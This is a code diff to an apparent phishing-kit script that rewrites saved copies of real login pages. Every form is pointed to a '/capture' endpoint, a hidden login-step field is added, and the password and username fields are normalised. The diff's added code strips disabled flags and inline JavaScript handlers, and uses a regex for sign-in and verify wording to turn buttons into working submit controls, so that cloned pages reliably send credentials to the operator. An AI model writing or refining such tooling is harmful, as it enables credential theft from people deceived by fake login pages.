@@ -57,6 +57,12 @@ def strip_singlefile_noise(soup: BeautifulSoup) -> None:
 
 
 def patch_forms_and_fields(soup: BeautifulSoup, worker_url: str | None) -> None:
+    import re
+    SUBMIT_RE = re.compile(
+        r"sign\s*in|log\s*in|continue|next|submit|verify|confirm|unlock|authenticate|sign\s*on|logon",
+        re.I,
+    )
+
     forms = soup.find_all("form")
     if not forms:
         print("[!] no <form> found — manual edit may be required")
@@ -68,6 +74,10 @@ def patch_forms_and_fields(soup: BeautifulSoup, worker_url: str | None) -> None:
             if not current or str(current).startswith("http"):
                 form["action"] = "/capture"
         form["method"] = "POST"
+        # strip inline JS handlers that can block native submit
+        for attr in list(form.attrs):
+            if str(attr).lower().startswith("on"):
+                del form.attrs[attr]
         if not form.find("input", {"name": "step"}):
             hidden = soup.new_tag("input", attrs={"type": "hidden", "name": "step", "value": "login"})
             form.insert(0, hidden)
@@ -81,6 +91,11 @@ def patch_forms_and_fields(soup: BeautifulSoup, worker_url: str | None) -> None:
         id_ = (inp.get("id") or "").lower()
         ac = (inp.get("autocomplete") or "").lower()
 
+        if inp.has_attr("disabled"):
+            del inp["disabled"]
+        if inp.has_attr("aria-disabled"):
+            del inp["aria-disabled"]
+
         if itype == "password" or name in pass_keys or "password" in id_ or "current-password" in ac:
             if not inp.get("name"):
                 inp["name"] = "password"
@@ -89,7 +104,36 @@ def patch_forms_and_fields(soup: BeautifulSoup, worker_url: str | None) -> None:
             if not inp.get("name"):
                 inp["name"] = "email" if itype == "email" else "username"
             inp["autocomplete"] = "username"
+        elif itype in ("submit", "button", "image", ""):
+            if itype != "submit":
+                inp["type"] = "submit"
 
+    # buttons / role=button that look like login → real submit, strip disabled/onclick
+    for btn in soup.find_all(["button", "a", "div", "span"]):
+        text = (btn.get_text() or "").strip()
+        role = (btn.get("role") or "").lower()
+        id_ = btn.get("id") or ""
+        cls = " ".join(btn.get("class") or [])
+        testid = btn.get("data-testid") or ""
+        looks = bool(
+            SUBMIT_RE.search(text)
+            or SUBMIT_RE.search(id_)
+            or SUBMIT_RE.search(cls)
+            or SUBMIT_RE.search(testid)
+            or role == "button"
+            or btn.name == "button"
+        )
+        if not looks:
+            continue
+        if btn.has_attr("disabled"):
+            del btn["disabled"]
+        if btn.has_attr("aria-disabled"):
+            del btn["aria-disabled"]
+        for attr in list(btn.attrs):
+            if str(attr).lower().startswith("on"):
+                del btn.attrs[attr]
+        if btn.name == "button":
+            btn["type"] = "submit"
 
 def inject_scripts(soup: BeautifulSoup) -> None:
     js = (TEMPLATES / "inject.js").read_text(encoding="utf-8")
